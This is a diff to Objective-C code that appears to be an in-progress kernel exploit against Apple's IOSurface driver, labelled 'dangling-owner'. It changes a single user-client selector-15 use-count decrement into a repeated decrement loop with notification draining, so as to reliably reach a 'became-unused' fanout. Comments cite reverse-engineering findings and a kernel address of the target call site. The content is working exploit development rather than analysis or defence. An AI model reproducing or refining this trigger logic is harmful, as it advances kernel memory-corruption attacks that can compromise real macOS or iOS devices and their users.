@@ -82,7 +82,7 @@ typedef void (*p199_rel_t)(CFTypeRef);
 typedef void (*p199_ucv_t)(CFTypeRef);
 typedef int  (*p199_ucg_t)(CFTypeRef);
 
-#define P199_BUILD      @"p199-dangling-owner-v7-regfirst"
+#define P199_BUILD      @"p199-dangling-owner-v8-deccount"
 #define P199_N_DANGLE   8
 #define P199_CHURN      64
 
@@ -380,23 +380,24 @@ static CFTypeRef p199_mk_surf(void) {
         if (r == KERN_SUCCESS) anyRegistered = YES;
     }
     if (anyRegistered && s) {
-        /* v5: THE TRIGGER (RE Q3) — sel-15, scalar {sid, 0}, is the
-           userland-reachable decrement: per-client CAS at client+0x90 ->
-           root walk -> the fanout (0xfffffe000a3ba510 — the ONLY fanout
-           call site in the kext). HONEST CORRECTION of v4: the userland
-           IOSurfaceIncrement/DecrementUseCount moved a framework-side
-           counter; the kernel use-count never moved and no transition
-           fired. sel-4 attach (the pin side) + sel-15 (the decrement) is
-           the deterministic 0->pinned->unused sequence. */
+        /* v8: THE DECREMENT LOOP. The v7 tap: sel-15 kr=0 (the decrement RAN,
+           post-attach, clients[sid] populated) but no notification — decode:
+           the surface is pinned TWICE (the framework's sel-0 create+attach
+           pinned it once; our sel-4 attach pinned it again — the RE: the
+           increment side is the attach pin). Use count 2 -> one decrement
+           -> 1 -> still used -> no became-unused -> no fanout. Loop the
+           decrement (saturating CAS per the RE) and drain after each. */
         if (sGetUse) O([NSString stringWithFormat:@"[A] framework use-count (informational): %d", sGetUse(s)]);
-        uint64_t dec[2] = { sid, 0 };
-        uint32_t decOutN = 0;
-        kern_return_t kr15 = sMethod ? sMethod(conn, 15, dec, 2, NULL, 0, NULL, &decOutN, NULL, NULL)
-                                     : (kern_return_t)0xe00002c7;
-        O([NSString stringWithFormat:@"[A] sel-15 {sid=%u, 0} -> kr=%#x (the decrement -> became-unused "
-                                    @"-> fanout to EVERY registered node)", sid, (unsigned)kr15]);
         p199_msg_t m = {0};
         int got = 0;
+        for (int round = 0; round < 6 && !got; round++) {
+            uint64_t dec[2] = { sid, 0 };
+            uint32_t decOutN = 0;
+            kern_return_t kr15 = sMethod ? sMethod(conn, 15, dec, 2, NULL, 0, NULL, &decOutN, NULL, NULL)
+                                         : (kern_return_t)0xe00002c7;
+            O([NSString stringWithFormat:@"[A] sel-15 {sid=%u, 0} round %d -> kr=%#x", sid, round, (unsigned)kr15]);
+            for (int i = 0; i < 2 && !got; i++) got = p199_drain(wp, &m);
+        }
         for (int i = 0; i < 10 && !got; i++) got = p199_drain(wp, &m);
         if (got) {
             O([NSString stringWithFormat:@"=== CLEAN-FANOUT RECEIPT: msgh_id=0x%x msgh_size=0x%x (%@ record "
